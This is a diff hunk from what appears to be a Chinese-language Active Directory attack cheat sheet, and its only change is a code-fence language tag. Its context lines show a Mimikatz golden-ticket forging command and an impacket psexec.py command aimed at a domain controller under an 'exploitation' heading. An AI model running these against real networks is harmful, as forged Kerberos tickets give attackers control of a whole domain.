@@ -149,7 +149,7 @@ kerberos::golden /domain:domain.com /sid:S-1-5-21-xxx /krbtgt:hash /user:admin /
 
 ### 利用
 
-```
+```text
 psexec.py -k domain -target dc_ip
 ```
 
